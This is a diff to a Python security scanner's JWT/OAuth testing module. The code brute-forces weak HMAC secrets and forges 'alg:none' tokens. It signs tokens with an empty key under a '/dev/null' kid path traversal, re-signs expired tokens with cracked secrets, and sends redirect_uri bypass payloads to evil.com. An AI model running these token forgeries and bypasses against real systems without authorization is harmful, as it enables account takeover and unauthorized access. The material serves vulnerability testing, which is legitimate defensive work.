@@ -20,10 +20,12 @@ logger = logging.getLogger(__name__)
 
 _WEAK_SECRETS = [
     "secret", "password", "123456", "key", "jwt_secret",
-    "supersecret", "mysecret", "secret123", "changeme",
+    "supersecret", "mysecret", "secret123", "changeme", "change-me",
     "your-256-bit-secret", "your-secret-key", "", "null",
     "undefined", "test", "qwerty", "letmein", "welcome",
     "default", "admin", "token", "jwt", "signing_key",
+    "dev-secret", "secret-key", "development", "production",
+    "my-secret-key", "123456789", "s3cr3t",
 ]
 
 
@@ -32,7 +34,9 @@ def _b64url_encode(data: bytes) -> str:
 
 
 def _b64url_decode(s: str) -> bytes:
-    s += "=" * (4 - len(s) % 4)
+    rem = len(s) % 4
+    if rem:
+        s += "=" * (4 - rem)
     return base64.urlsafe_b64decode(s)
 
 
@@ -60,11 +64,14 @@ class JWTOAuthTester:
 
         import asyncio
 
-        tasks = [
-            self._test_jwt(token, endpoint)
-            for token in tokens[:5]
-            for endpoint in endpoints[:3]
-        ]
+        # Deduplicate passive JWT hygiene/weak-secret checks per token (target endpoint independent)
+        tested_token_hygiene: set[str] = set()
+        tasks = []
+        for token in tokens[:5]:
+            do_hygiene = token not in tested_token_hygiene
+            tested_token_hygiene.add(token)
+            for idx, endpoint in enumerate(endpoints[:3]):
+                tasks.append(self._test_jwt(token, endpoint, check_hygiene=(do_hygiene and idx == 0)))
         tasks.append(self._test_oauth(target))
         results = await asyncio.gather(*tasks, return_exceptions=True)
         for r in results:
@@ -76,8 +83,9 @@ class JWTOAuthTester:
     # ── JWT Tests ─────────────────────────────────────────────────────────────
 
     async def _test_jwt(
-        self, token: str, endpoint: str
+        self, token: str, endpoint: str, check_hygiene: bool = True
     ) -> list[dict[str, Any]]:
+        from phantomscan.modules.waf_detector import is_waf_block_page
         findings: list[dict[str, Any]] = []
 
         try:
@@ -85,23 +93,74 @@ class JWTOAuthTester:
         except Exception:
             return findings
 
-        # Test 1: None algorithm
-        none_findings = await self._test_none_alg(payload, endpoint)
-        findings.extend(none_findings)
+        if not isinstance(header, dict) or not isinstance(payload, dict) or "alg" not in header:
+            return findings
 
-        # Test 2: Weak secret brute-force
-        weak_findings = self._test_weak_secret(token, header, target=endpoint)
+        # Check passive token claim hygiene (missing exp)
+        if check_hygiene and "exp" not in payload:
+            findings.append({
+                "id": "JWT-MISSING-EXPIRY",
+                "title": "JWT Token Missing Expiration ('exp') Claim",
+                "severity": "medium",
+                "confidence": "high",
+                "category": "jwt",
+                "verification_method": "passive_observation",
+                "module": "jwt_oauth",
+                "target": endpoint,
+                "evidence": (
+                    f"Decoded JWT payload from {endpoint} omits 'exp' claim; "
+                    f"tokens without an expiration live indefinitely unless explicitly revoked."
+                ),
+                "recommendation": "Include a short-lived 'exp' claim in all JWT tokens and validate it server-side. CWE-613.",
+                "references": ["https://cwe.mitre.org/data/definitions/613.html"],
+            })
+
+        # Test 2 (offline first): Weak secret brute-force
+        weak_findings = self._test_weak_secret(token, header, target=endpoint) if check_hygiene else []
         findings.extend(weak_findings)
+        cracked_secret: str | None = None
+        if weak_findings:
+            m_sec = re.search(r"JWT HMAC secret cracked: '([^']*)'", weak_findings[0].get("evidence", ""))
+            if m_sec:
+                cracked_secret = m_sec.group(1)
 
-        # Test 3: Expired token acceptance
-        expiry_findings = await self._test_expiry(payload, header, endpoint)
-        findings.extend(expiry_findings)
+        # Baseline guard: verify endpoint doesn't simply return 404/3xx/WAF/HTML without auth
+        requires_auth = True
+        try:
+            unauth_resp = await self.http.get(endpoint, retries=1)
+            unauth_st = getattr(unauth_resp, "status", 0)
+            unauth_ct = str(getattr(unauth_resp, "content_type", "") or "").lower()
+            unauth_body = unauth_resp.text() if hasattr(unauth_resp, "text") and callable(unauth_resp.text) else ""
+            if unauth_st in (301, 302, 303, 307, 308, 404, 405) or unauth_st >= 500:
+                requires_auth = False
+            elif unauth_st == 200 and "json" not in unauth_ct:
+                requires_auth = False
+            elif is_waf_block_page(unauth_body, unauth_st, getattr(unauth_resp, "headers", None)):
+                requires_auth = False
+        except Exception:
+            requires_auth = False
+
+        if requires_auth:
+            # Test 1: None algorithm
+            none_findings = await self._test_none_alg(payload, endpoint)
+            findings.extend(none_findings)
+
+            # Test 3: Key ID (kid) path traversal with /dev/null empty HMAC key
+            kid_findings = await self._test_kid_injection(header, payload, endpoint)
+            findings.extend(kid_findings)
+
+            # Test 4: Expired token acceptance (only with real signature, never alg:none)
+            expiry_findings = await self._test_expiry(
+                payload, header, endpoint, original_token=token, cracked_secret=cracked_secret
+            )
+            findings.extend(expiry_findings)
 
         return findings
 
     async def _test_none_alg(
         self, payload: dict[str, Any], endpoint: str
     ) -> list[dict[str, Any]]:
+        from phantomscan.modules.waf_detector import is_waf_block_page
         findings: list[dict[str, Any]] = []
         for alg in ("none", "None", "NONE", "nOnE"):
             forged = self._forge_jwt({"alg": alg, "typ": "JWT"}, payload, "")
@@ -112,6 +171,14 @@ class JWTOAuthTester:
                     retries=1,
                 )
                 if response.status == 200:
+                    ct = str(getattr(response, "content_type", "") or "").lower()
+                    body_txt = response.text() if hasattr(response, "text") and callable(response.text) else ""
+                    if is_waf_block_page(body_txt, response.status, getattr(response, "headers", None)):
+                        continue
+                    if "html" in ct and "<html" in body_txt[:400].lower():
+                        continue
+                    if '"error"' in body_txt[:200].lower() or '"unauthorized"' in body_txt[:200].lower():
+                        continue
                     findings.append({
                         "id": "JWT-NONE-ALG",
                         "title": "JWT None Algorithm Accepted",
@@ -185,24 +252,92 @@ class JWTOAuthTester:
                 return findings
         return findings
 
-    async def _test_expiry(
-        self, payload: dict[str, Any], header: dict[str, Any], endpoint: str
+    async def _test_kid_injection(
+        self, header: dict[str, Any], payload: dict[str, Any], endpoint: str
     ) -> list[dict[str, Any]]:
+        """Test for 'kid' header path traversal using /dev/null empty signing key."""
         findings: list[dict[str, Any]] = []
-        expired_payload = dict(payload)
-        expired_payload["exp"] = 1577836800  # 2020-01-01
+        for kid_payload in ("../../../../../../dev/null", "/dev/null", "../../../../dev/null"):
+            forged_hdr = {"alg": "HS256", "typ": "JWT", "kid": kid_payload}
+            h_str = _b64url_encode(json.dumps(forged_hdr, separators=(",", ":")).encode())
+            p_str = _b64url_encode(json.dumps(payload, separators=(",", ":")).encode())
+            sig = _b64url_encode(hmac.new(b"", f"{h_str}.{p_str}".encode("ascii"), "sha256").digest())
+            forged = f"{h_str}.{p_str}.{sig}"
+            try:
+                response = await self.http.get(
+                    endpoint,
+                    headers={"Authorization": f"Bearer {forged}"},
+                    retries=1,
+                )
+                if getattr(response, "status", 0) == 200:
+                    ct = str(getattr(response, "content_type", "") or "").lower()
+                    body_low = response.text().lower() if hasattr(response, "text") and callable(response.text) else ""
+                    if ("json" in ct or body_low.strip().startswith("{")) and "error" not in body_low[:80]:
+                        findings.append({
+                            "id": "JWT-KID-TRAVERSAL",
+                            "title": "JWT 'kid' Header Path Traversal Accepted",
+                            "severity": "critical",
+                            "confidence": "high",
+                            "category": "jwt",
+                            "verification_method": "active_confirmation",
+                            "module": "jwt_oauth",
+                            "target": endpoint,
+                            "evidence": (
+                                f"JWT signed with empty key and kid='{kid_payload}' returned HTTP 200 from {endpoint}."
+                            ),
+                            "recommendation": (
+                                "Sanitize and strictly whitelist 'kid' header values against known key IDs; never resolve filesystem paths directly from 'kid'. CWE-347, CWE-22."
+                            ),
+                            "references": ["https://cwe.mitre.org/data/definitions/347.html"],
+                        })
+                        return findings
+            except Exception:
+                continue
+        return findings
 
-        # We can only test expiry enforcement with none-alg or a known secret
-        forged = self._forge_jwt(
-            {"alg": "none", "typ": "JWT"}, expired_payload, ""
-        )
+    async def _test_expiry(
+        self,
+        payload: dict[str, Any],
+        header: dict[str, Any],
+        endpoint: str,
+        original_token: str | None = None,
+        cracked_secret: str | None = None,
+    ) -> list[dict[str, Any]]:
+        """Verify JWT expiration enforcement using validly signed tokens (never alg:none)."""
+        import time as _time
+        findings: list[dict[str, Any]] = []
+
+        test_token: str | None = None
+        exp_val = payload.get("exp")
+        # Case A: Original observed token is already expired — check if server still accepts it
+        if isinstance(exp_val, (int, float)) and exp_val < _time.time() and original_token:
+            test_token = original_token
+        # Case B: Weak secret was cracked — re-sign an expired token with the real HMAC secret
+        elif cracked_secret is not None:
+            expired_payload = dict(payload)
+            expired_payload["exp"] = 1577836800  # 2020-01-01
+            alg = header.get("alg", "HS256")
+            if alg not in ("HS256", "HS384", "HS512"):
+                alg = "HS256"
+            hash_name = {"HS256": "sha256", "HS384": "sha384", "HS512": "sha512"}[alg]
+            hdr = {"alg": alg, "typ": "JWT"}
+            h_str = _b64url_encode(json.dumps(hdr, separators=(",", ":")).encode())
+            p_str = _b64url_encode(json.dumps(expired_payload, separators=(",", ":")).encode())
+            sig = _b64url_encode(
+                hmac.new(cracked_secret.encode("utf-8"), f"{h_str}.{p_str}".encode("ascii"), hash_name).digest()
+            )
+            test_token = f"{h_str}.{p_str}.{sig}"
+
+        if not test_token:
+            return findings
+
         try:
             response = await self.http.get(
                 endpoint,
-                headers={"Authorization": f"Bearer {forged}"},
+                headers={"Authorization": f"Bearer {test_token}"},
                 retries=1,
             )
-            if response.status == 200:
+            if getattr(response, "status", 0) == 200:
                 findings.append({
                     "id": "JWT-EXPIRY-NOT-ENFORCED",
                     "title": "JWT Expiry Not Enforced",
@@ -213,7 +348,7 @@ class JWTOAuthTester:
                     "module": "jwt_oauth",
                     "target": endpoint,
                     "evidence": (
-                        f"Token with exp=2020-01-01 accepted by {endpoint}. "
+                        f"Validly signed expired JWT (exp={exp_val or 1577836800}) accepted by {endpoint} with HTTP 200. "
                         f"Sessions may never truly expire."
                     ),
                     "recommendation": (
@@ -232,7 +367,7 @@ class JWTOAuthTester:
         findings: list[dict[str, Any]] = []
         oauth_paths = [
             "/oauth/authorize", "/auth/authorize", "/oauth2/authorize",
-            "/connect/authorize", "/.well-known/openid-configuration",
+            "/connect/authorize",
         ]
 
         for path in oauth_paths:
@@ -240,12 +375,10 @@ class JWTOAuthTester:
             try:
                 response = await self.http.get(url, retries=1, allow_redirects=False)
                 if response.status in (200, 302, 303, 307):
-                    # Check for missing state parameter
+                    # Only flag missing state if an OAuth authorization flow actually issued a code/token without state
                     location = response.headers.get("location", "")
-                    body = response.text()
-                    combined = f"{location} {body} {url}"
-
-                    if "state=" not in combined and response.status in (302, 303, 307):
+                    loc_low = location.lower()
+                    if response.status in (302, 303, 307) and ("code=" in loc_low or "access_token=" in loc_low) and "state=" not in loc_low:
                         findings.append({
                             "id": "OAUTH-NO-STATE",
                             "title": "OAuth Missing State Parameter (CSRF)",
@@ -256,7 +389,7 @@ class JWTOAuthTester:
                             "module": "jwt_oauth",
                             "target": url,
                             "evidence": (
-                                f"OAuth redirect from {url} contains no "
+                                f"OAuth authorization response from {url} issued code/token without "
                                 f"'state' parameter. Location: {location[:200]}"
                             ),
                             "recommendation": (
@@ -275,6 +408,7 @@ class JWTOAuthTester:
         return findings
 
     async def _test_redirect_uri(self, oauth_url: str) -> list[dict[str, Any]]:
+        from urllib.parse import urlparse
         findings: list[dict[str, Any]] = []
         bypasses = [
             "redirect_uri=https://evil.com",
@@ -287,28 +421,31 @@ class JWTOAuthTester:
             try:
                 response = await self.http.get(test_url, retries=1, allow_redirects=False)
                 location = response.headers.get("location", "")
-                if response.status in (302, 303, 307) and "evil.com" in location:
-                    findings.append({
-                        "id": "OAUTH-REDIRECT-BYPASS",
-                        "title": "OAuth redirect_uri Validation Bypass",
-                        "severity": "critical",
-                        "confidence": "high",
-                        "category": "oauth",
-                        "verification_method": "active_confirmation",
-                        "module": "jwt_oauth",
-                        "target": oauth_url,
-                        "evidence": (
-                            f"Bypass payload: {bypass}\n"
-                            f"Server redirected to: {location[:200]}"
-                        ),
-                        "recommendation": (
-                            "Implement strict redirect_uri validation using "
-                            "exact string matching against pre-registered URIs. "
-                            "CWE-601."
-                        ),
-                        "references": ["https://cwe.mitre.org/data/definitions/601.html"],
-                    })
-                    return findings
+                if response.status in (302, 303, 307) and location:
+                    loc_host = (urlparse(location).hostname or "").lower()
+                    # Confirm redirect actually targets evil.com authority (not echoed in target error/login query param)
+                    if loc_host == "evil.com" or loc_host.endswith(".evil.com"):
+                        findings.append({
+                            "id": "OAUTH-REDIRECT-BYPASS",
+                            "title": "OAuth redirect_uri Validation Bypass",
+                            "severity": "critical",
+                            "confidence": "high",
+                            "category": "oauth",
+                            "verification_method": "active_confirmation",
+                            "module": "jwt_oauth",
+                            "target": oauth_url,
+                            "evidence": (
+                                f"Bypass payload: {bypass}\n"
+                                f"Server redirected to: {location[:200]}"
+                            ),
+                            "recommendation": (
+                                "Implement strict redirect_uri validation using "
+                                "exact string matching against pre-registered URIs. "
+                                "CWE-601."
+                            ),
+                            "references": ["https://cwe.mitre.org/data/definitions/601.html"],
+                        })
+                        return findings
             except Exception:
                 continue
         return findings
